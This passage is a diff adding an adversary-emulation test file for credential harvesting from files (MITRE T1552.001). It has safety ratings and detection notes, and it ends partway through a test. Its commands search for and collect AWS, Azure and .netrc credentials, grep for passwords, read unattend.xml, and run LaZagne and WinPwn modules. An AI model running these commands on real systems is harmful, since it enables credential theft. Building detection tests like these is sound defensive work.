@@ -1,0 +1,1687 @@
+attack_technique: T1552.001
+display_name: 'Unsecured Credentials: Credentials In Files'
+tactics:
+  - credential-access
+description: |
+  Adversaries search local file systems and shares for files that contain credentials: configuration files, scripts, CI/CD pipeline definitions, cloud and container CLI credential stores (AWS, Azure, Google Cloud, Docker, Kubernetes), database client files, setup answer files, and documents where users keep passwords.
+
+  The searches use ordinary tools (find, grep, findstr, PowerShell) or dedicated tools such as Snaffler and LaZagne. What gives them away is breadth: many credential-bearing files read in a short time by one process or account.
+defenses:
+  - 'Keeping secrets out of files: use credential managers, cloud workload identities and secret stores instead
+    of plain-text config.'
+  - Restricting file permissions on credential stores (for example 600 on ~/.aws/credentials and kubeconfigs).
+  - File access auditing or canary credential files that alert when read.
+tests:
+  - id: 6d845105-ceff-4fb7-8f17-807624af6a76
+    name: AWS credential files located
+    description: Searches the file system for AWS CLI credential files (~/.aws/credentials) and prints their paths.
+    source:
+      type: art
+      art_guid: 37807632-d3da-442e-8c2e-00f44928ff8f
+      art_name: Find AWS credentials
+      changes: Permission errors no longer fail the test; the paths found are never stored.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filename:
+        description: File name to look for.
+        type: string
+        default: credentials
+    execute:
+      shell: sh
+      command: |
+        find #{file_path} -path '*/.aws/#{filename}' -type f 2>/dev/null || true
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs and prints the paths of any AWS credential files.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: find searching for .aws/credentials across home directories, especially from web or service accounts.
+      false_positives: Backup and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: d054db1f-3729-47a0-8717-801192bad76f
+    name: Browser and system credentials extracted with LaZagne (macOS)
+    description: 'Runs LaZagne''s macOS module to recover saved passwords from browsers, keychains and other applications.
+      LaZagne is not downloaded by the runner: point lazagne_path at your copy of the Mac laZagne.py. Prints credentials,
+      so its output is never stored.'
+    source:
+      type: art
+      art_guid: 9e507bb8-1d30-4e3b-a49b-cb5727d7ea79
+      art_name: Extract Browser and System credentials with LaZagne
+      changes: Skipped until a LaZagne copy is provided (ART runs laZagne.py from the current folder); uses the Python
+        interpreter named in the input; output is never stored; the exit code is the success check.
+    platforms:
+      - macos
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      lazagne_path:
+        description: Path to LaZagne's Mac/laZagne.py.
+        type: path
+        default: /opt/LaZagne/Mac/laZagne.py
+      python:
+        description: Python interpreter to run LaZagne with (ART uses python2).
+        type: string
+        default: python3
+    dependencies:
+      - check: 'command -v #{python} >/dev/null 2>&1 && [ -f "#{lazagne_path}" ]'
+        shell: sh
+        description: The Python interpreter and your LaZagne copy (lazagne_path) are present
+    execute:
+      shell: bash
+      command: |
+        #{python} "#{lazagne_path}" all
+    sensitive_output: true
+    success_criteria: LaZagne runs all modules and exits 0.
+    cleanup:
+      shell: bash
+      command: 'true'
+    analyst_notes:
+      triage: Python processes reading browser login databases and keychain files.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+      - https://github.com/AlessandroZ/LaZagne
+
+  - id: b3200846-1aff-43cb-9ed1-91252a46cdb5
+    name: Files searched for the word 'password' with grep
+    description: Recursively searches files for the string 'password', a crude but common way to find secrets. Prints
+      matching lines, so its output is never stored. It skips /proc, /sys and /dev, where grep can hang.
+    source:
+      type: art
+      art_guid: bd4cf0d1-7646-474e-8610-78ccf5a097c4
+      art_name: Extract passwords with grep
+      changes: Skips /proc, /sys and /dev, where ART's grep can hang; permission errors no longer matter (ART always
+        exits 0); output is never stored.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+    execute:
+      shell: sh
+      command: |
+        command -v grep >/dev/null || exit 1
+        grep -ri --exclude-dir=proc --exclude-dir=sys --exclude-dir=dev password #{file_path} 2>/dev/null || true
+      timeout_seconds: 3600
+    sensitive_output: true
+    success_criteria: grep searches the tree and prints any lines containing 'password'.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: grep -r password (or pass, pwd) over large directory trees from interactive or web shells.
+      false_positives: Developers searching code.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: e296341a-9623-4a7e-aab5-b3c2a8e07ca1
+    name: Documents searched for passwords with findstr
+    description: Searches XML, Word, text and Excel files under a folder for 'pass' with findstr /si, then lists everything
+      and filters for 'password'. Prints matches, so its output is never stored.
+    source:
+      type: art
+      art_guid: 0e56bf29-ff49-4ea5-9af4-3b81283fd513
+      art_name: Extracting passwords with findstr
+      changes: Searches the user's profile (ART searches whatever folder the runner is in); output is never stored;
+        success checks the search ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      search_path:
+        description: Folder to search.
+        type: path
+        default: $env:USERPROFILE
+    execute:
+      shell: powershell
+      command: |
+        Set-Location "#{search_path}"
+        findstr /si pass *.xml *.doc *.txt *.xls
+        Get-ChildItem -Recurse -ErrorAction SilentlyContinue | Select-String -ErrorAction SilentlyContinue -Pattern password
+        if (-not $?) { Write-Error "the search failed"; exit 1 }
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: findstr and Select-String search the folder tree for password strings.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: findstr /si pass over document folders; Select-String for password across a profile.
+      false_positives: Rare outside admin troubleshooting.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: a546b718-cd68-4fff-a459-da9bf85a31f1
+    name: Windows setup answer files read (unattend.xml)
+    description: Reads the Windows setup answer files in C:\Windows\Panther, which can contain local administrator
+      passwords from deployment. Output may contain a password, so it is never stored.
+    source:
+      type: art
+      art_guid: 367d4004-5fc0-446d-823f-960c74ae52c3
+      art_name: Access unattend.xml
+      changes: Skipped where neither answer file exists (ART fails); reads whichever exists; output is never stored.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if exist C:\Windows\Panther\unattend.xml (exit /b 0) else if exist C:\Windows\Panther\Unattend\unattend.xml
+          (exit /b 0) else (exit /b 1)
+        shell: cmd
+        description: An unattend.xml answer file exists in C:\Windows\Panther
+    execute:
+      shell: cmd
+      command: |
+        if exist C:\Windows\Panther\unattend.xml type C:\Windows\Panther\unattend.xml
+        if exist C:\Windows\Panther\Unattend\unattend.xml type C:\Windows\Panther\Unattend\unattend.xml
+        if not exist C:\Windows\Panther\unattend.xml if not exist C:\Windows\Panther\Unattend\unattend.xml exit /b 1
+    sensitive_output: true
+    success_criteria: At least one unattend.xml is read.
+    cleanup:
+      shell: cmd
+      command: echo Nothing to clean up
+    analyst_notes:
+      triage: Any process other than setup reading Panther\unattend.xml.
+      false_positives: Deployment troubleshooting.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: e642a7c0-82a0-41f0-8947-6668f0e0bc35
+    name: .netrc credential files collected
+    description: Searches the file system for .netrc files (used by git and curl for stored logins) and copies their
+      contents into one file, as attackers do to harvest secrets. Searching from / can take a while. The output contains
+      any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: da4f751a-020b-40d7-b9ff-d433b7799803
+      art_name: Find and Access Github Credentials
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filename:
+        description: File name to look for.
+        type: string
+        default: .netrc
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        find #{file_path} -name '#{filename}' -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for .netrc, followed by reads of the files.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: 69bb8181-880b-4010-a037-084ec47d33b7
+    name: Sensitive files located (through WinPwn)
+    description: Loads WinPwn and searches local drives for files that commonly hold credentials. WinPwn downloads
+      further scripts and tools from GitHub while it runs, so this test is not fully repeatable and needs internet
+      access. It runs in its own working folder, which cleanup removes. Its output can contain credentials, so it
+      is never stored.
+    source:
+      type: art
+      art_guid: 114dd4e3-8d1c-4ea7-bb8d-8d8f6aca21f0
+      art_name: WinPwn - sensitivefiles
+      changes: WinPwn.ps1 comes from the hash-pinned manifest (ART downloads it at run time); runs in its own folder
+        so tool and result files never land in the current directory; skipped when GitHub is unreachable; output is
+        never stored; success checks the function loaded and completed.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      work_folder:
+        description: Working folder for WinPwn's tool and result files.
+        type: path
+        default: $env:TEMP\simtest-winpwn-sensitivefiles
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{work_folder}" | Out-Null
+        Set-Location "#{work_folder}"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command sensitivefiles -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { sensitivefiles -noninteractive -consoleoutput } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: WinPwn loads and sensitivefiles completes without a terminating error.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item -Path "#{work_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{work_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: AMSI and 4104 show WinPwn functions; powershell.exe makes many requests to raw.githubusercontent.com,
+        then reads many files.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: caa1a0e2-f93c-4c34-9a33-61ac081c30a8
+    name: File shares searched for credentials with Snaffler (through WinPwn)
+    description: Loads WinPwn and runs Snaffler, which hunts for credentials and secrets in files on reachable shares.
+      WinPwn downloads further scripts and tools from GitHub while it runs, so this test is not fully repeatable and
+      needs internet access. It runs in its own working folder, which cleanup removes. Its output can contain credentials,
+      so it is never stored.
+    source:
+      type: art
+      art_guid: fdd0c913-714b-4c13-b40f-1824d6c015f2
+      art_name: WinPwn - Snaffler
+      changes: WinPwn.ps1 comes from the hash-pinned manifest (ART downloads it at run time); runs in its own folder
+        so tool and result files never land in the current directory; skipped when GitHub is unreachable; output is
+        never stored; success checks the function loaded and completed.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      work_folder:
+        description: Working folder for WinPwn's tool and result files.
+        type: path
+        default: $env:TEMP\simtest-winpwn-snaffler
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{work_folder}" | Out-Null
+        Set-Location "#{work_folder}"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command Snaffler -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { Snaffler -noninteractive -consoleoutput } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: WinPwn loads and Snaffler completes without a terminating error.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item -Path "#{work_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{work_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: AMSI and 4104 show WinPwn functions; powershell.exe makes many requests to raw.githubusercontent.com,
+        then reads many files.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: 57057ee3-eb10-49ca-a4a9-4f8b6f46164c
+    name: PowerShell history and logs searched for secrets (through WinPwn)
+    description: Loads WinPwn and searches PowerShell history and related files for passwords. WinPwn downloads further
+      scripts and tools from GitHub while it runs, so this test is not fully repeatable and needs internet access.
+      It runs in its own working folder, which cleanup removes. Its output can contain credentials, so it is never
+      stored.
+    source:
+      type: art
+      art_guid: 75f66e03-37d3-4704-9520-3210efbe33ce
+      art_name: WinPwn - powershellsensitive
+      changes: WinPwn.ps1 comes from the hash-pinned manifest (ART downloads it at run time); runs in its own folder
+        so tool and result files never land in the current directory; skipped when GitHub is unreachable; output is
+        never stored; success checks the function loaded and completed.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      work_folder:
+        description: Working folder for WinPwn's tool and result files.
+        type: path
+        default: $env:TEMP\simtest-winpwn-powershellsensitive
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{work_folder}" | Out-Null
+        Set-Location "#{work_folder}"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command powershellsensitive -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { powershellsensitive -consoleoutput -noninteractive } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: WinPwn loads and powershellsensitive completes without a terminating error.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item -Path "#{work_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{work_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: AMSI and 4104 show WinPwn functions; powershell.exe makes many requests to raw.githubusercontent.com,
+        then reads many files.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: c6689ef1-50e3-4985-8140-8405ac8eca47
+    name: Local files hunted for passwords with passhunt (through WinPwn)
+    description: Loads WinPwn and runs passhunt against local drives. WinPwn downloads further scripts and tools from
+      GitHub while it runs, so this test is not fully repeatable and needs internet access. It runs in its own working
+      folder, which cleanup removes. Its output can contain credentials, so it is never stored.
+    source:
+      type: art
+      art_guid: 00e3e3c7-6c3c-455e-bd4b-461c7f0e7797
+      art_name: WinPwn - passhunt
+      changes: WinPwn.ps1 comes from the hash-pinned manifest (ART downloads it at run time); runs in its own folder
+        so tool and result files never land in the current directory; skipped when GitHub is unreachable; output is
+        never stored; success checks the function loaded and completed.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      work_folder:
+        description: Working folder for WinPwn's tool and result files.
+        type: path
+        default: $env:TEMP\simtest-winpwn-passhunt
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{work_folder}" | Out-Null
+        Set-Location "#{work_folder}"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command passhunt -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { passhunt -local $true -noninteractive } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: WinPwn loads and passhunt completes without a terminating error.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item -Path "#{work_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{work_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: AMSI and 4104 show WinPwn functions; powershell.exe makes many requests to raw.githubusercontent.com,
+        then reads many files.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: c8ab2b89-6536-479e-9a73-cab101b29870
+    name: Saved remote-access sessions harvested with SessionGopher (through WinPwn)
+    description: Loads WinPwn and runs SessionGopher, which extracts saved PuTTY, WinSCP, RDP and other session credentials.
+      WinPwn downloads further scripts and tools from GitHub while it runs, so this test is not fully repeatable and
+      needs internet access. It runs in its own working folder, which cleanup removes. Its output can contain credentials,
+      so it is never stored.
+    source:
+      type: art
+      art_guid: c9dc9de3-f961-4284-bd2d-f959c9f9fda5
+      art_name: WinPwn - SessionGopher
+      changes: WinPwn.ps1 comes from the hash-pinned manifest (ART downloads it at run time); runs in its own folder
+        so tool and result files never land in the current directory; skipped when GitHub is unreachable; output is
+        never stored; success checks the function loaded and completed.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      work_folder:
+        description: Working folder for WinPwn's tool and result files.
+        type: path
+        default: $env:TEMP\simtest-winpwn-sessiongopher
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{work_folder}" | Out-Null
+        Set-Location "#{work_folder}"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command sessionGopher -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { sessionGopher -noninteractive -consoleoutput } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: WinPwn loads and sessionGopher completes without a terminating error.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item -Path "#{work_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{work_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: AMSI and 4104 show WinPwn functions; powershell.exe makes many requests to raw.githubusercontent.com,
+        then reads many files.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: 1bdf9f36-c3c4-4b62-87ec-c1729c1af6f2
+    name: Local cloud credentials looted with SharpCloud (through WinPwn)
+    description: Loads WinPwn and runs SharpCloud, which looks for AWS, Azure and Google Cloud credential files. WinPwn
+      downloads further scripts and tools from GitHub while it runs, so this test is not fully repeatable and needs
+      internet access. It runs in its own working folder, which cleanup removes. Its output can contain credentials,
+      so it is never stored.
+    source:
+      type: art
+      art_guid: aaa87b0e-5232-4649-ae5c-f1724a4b2798
+      art_name: WinPwn - Loot local Credentials - AWS, Microsoft Azure, and Google Compute credentials
+      changes: WinPwn.ps1 comes from the hash-pinned manifest (ART downloads it at run time); runs in its own folder
+        so tool and result files never land in the current directory; skipped when GitHub is unreachable; output is
+        never stored; success checks the function loaded and completed.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      work_folder:
+        description: Working folder for WinPwn's tool and result files.
+        type: path
+        default: $env:TEMP\simtest-winpwn-sharpcloud
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{work_folder}" | Out-Null
+        Set-Location "#{work_folder}"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command SharpCloud -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { SharpCloud -consoleoutput -noninteractive } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: WinPwn loads and SharpCloud completes without a terminating error.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item -Path "#{work_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{work_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: AMSI and 4104 show WinPwn functions; powershell.exe makes many requests to raw.githubusercontent.com,
+        then reads many files.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: 1c9ffda1-e32e-4fe2-bd7b-b1321baa1df1
+    name: Credential Manager files listed with PowerShell
+    description: Lists the hidden files in the user's Credentials folders, where Windows Credential Manager stores
+      DPAPI-protected saved credentials, a first step before decrypting them.
+    source:
+      type: art
+      art_guid: 0d4f2281-f720-4572-adc8-d5bb1618affe
+      art_name: List Credential Files via PowerShell
+      changes: Runs without admin rights, which reading one's own profile does not need; skipped when the user has
+        no Credentials folder; success checks a listing ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if ((Test-Path "$env:APPDATA\Microsoft\Credentials") -or (Test-Path "$env:LOCALAPPDATA\Microsoft\Credentials"))
+          { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The user has a Windows Credential Manager folder
+    execute:
+      shell: powershell
+      command: |
+        $usernameinfo = (Get-ChildItem Env:USERNAME).Value
+        $a = Get-ChildItem -Hidden C:\Users\$usernameinfo\AppData\Roaming\Microsoft\Credentials\ -ErrorAction SilentlyContinue
+        $b = Get-ChildItem -Hidden C:\Users\$usernameinfo\AppData\Local\Microsoft\Credentials\ -ErrorAction SilentlyContinue
+        $a; $b
+        if (-not ((Test-Path C:\Users\$usernameinfo\AppData\Roaming\Microsoft\Credentials) -or (Test-Path C:\Users\$usernameinfo\AppData\Local\Microsoft\Credentials))) { exit 1 }
+    success_criteria: The Credentials folders are listed.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Processes other than lsass or Credential Manager enumerating Microsoft\Credentials folders.
+      false_positives: Backup software.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: a4fc9240-3ea9-44e0-ab1f-e475702316c0
+    name: Credential Manager files listed with dir
+    description: Lists the hidden files in the user's Credentials folders with dir /a:h.
+    source:
+      type: art
+      art_guid: b0cdacf6-8949-4ffe-9274-a9643a788e55
+      art_name: List Credential Files via Command Prompt
+      changes: Runs without admin rights; skipped when the user has no Credentials folder; succeeds if either folder
+        is listed.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if ((Test-Path "$env:APPDATA\Microsoft\Credentials") -or (Test-Path "$env:LOCALAPPDATA\Microsoft\Credentials"))
+          { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The user has a Windows Credential Manager folder
+    execute:
+      shell: cmd
+      command: |
+        dir /a:h C:\Users\%USERNAME%\AppData\Local\Microsoft\Credentials\ 2>nul
+        dir /a:h C:\Users\%USERNAME%\AppData\Roaming\Microsoft\Credentials\ 2>nul
+        if not exist C:\Users\%USERNAME%\AppData\Local\Microsoft\Credentials\ if not exist C:\Users\%USERNAME%\AppData\Roaming\Microsoft\Credentials\ exit /b 1
+    success_criteria: At least one Credentials folder is listed.
+    cleanup:
+      shell: cmd
+      command: echo Nothing to clean up
+    analyst_notes:
+      triage: cmd.exe dir /a:h on Microsoft\Credentials paths.
+      false_positives: Rare.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: c304a040-8633-4120-a27e-94399944e1b4
+    name: Azure CLI token caches collected
+    description: Searches the file system for Azure CLI token caches (~/.azure/msal_token_cache.json) and copies their
+      contents into one file, as attackers do to harvest secrets. Searching from / can take a while. The output contains
+      any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: a8f6148d-478a-4f43-bc62-5efee9f931a4
+      art_name: Find Azure credentials
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
